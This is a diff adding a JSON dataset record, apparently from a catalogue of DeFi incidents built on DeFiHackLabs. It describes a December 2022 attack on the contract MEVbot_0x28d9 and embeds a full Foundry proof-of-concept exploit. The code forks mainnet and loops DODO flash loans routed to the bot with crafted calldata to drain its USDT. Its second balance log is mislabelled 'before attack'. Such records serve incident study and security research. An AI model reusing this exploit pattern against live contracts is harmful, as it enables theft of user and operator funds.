@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20221201_mevbot0x28d9",
+  "slug": "mevbot0x28d9_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "MEVbot_0x28d9",
+  "attack_date": "2022-12-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "MEVbot_0x28d9 - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~1300 $USDC\n// Attacker : https://etherscan.io/address/0xb61e7f192a9ad5d11e2452f53d0ddf91b58239dc\n// Attack Contract : https://etherscan.io/address/0x0757d02596ef9840048def00eeb8e0f3862cc7ca\n// Vulnerable Contract : https://etherscan.io/address/0x28d949fdfb5d9ea6b604fa6fee3d6548ea779f17\n// Attack Tx : https://etherscan.io/tx/0x313d23bdd9277717e3088f32c976479c09d4b8a94d5d94deb835d157fd0850ce\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IDPPAdvanced {\n    function flashLoan(uint256 baseAmount, uint256 quoteAmount, address assetTo, bytes calldata data) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n    IERC20 USDT = IERC20(0xdAC17F958D2ee523a2206206994597C13D831ec7);\n    IDPPAdvanced DODO = IDPPAdvanced(0x3058EF90929cb8180174D74C507176ccA6835D73);\n    address MevBot_addr = 0x28d949Fdfb5d9ea6B604fA6FEe3D6548ea779F17;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 16_157_843 - 1);\n        vm.label(address(USDC), \"USDC\");\n        vm.label(address(USDT), \"USDT\");\n        vm.label(address(DODO), \"DODO\");\n        vm.label(address(MevBot_addr), \"MevBot_addr\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Attacker USDC balance before attack\", USDC.balanceOf(address(this)), 6);\n        bytes memory data = abi.encode(address(this), 16_777_120 * 110 / 100, 0, 0);\n        while (USDT.balanceOf(MevBot_addr) > 20 * 1e6) {\n            DODO.flashLoan(0, 16_777_120, MevBot_addr, data);\n        }\n        DODO.flashLoan(0, USDT.balanceOf(MevBot_addr), MevBot_addr, data);\n        emit log_named_decimal_uint(\"Attacker USDC balance before attack\", USDC.balanceOf(address(this)), 6);\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-12/MEVbot_0x28d9_exp.sol",
+    "is_unlisted": true
+  }
+}
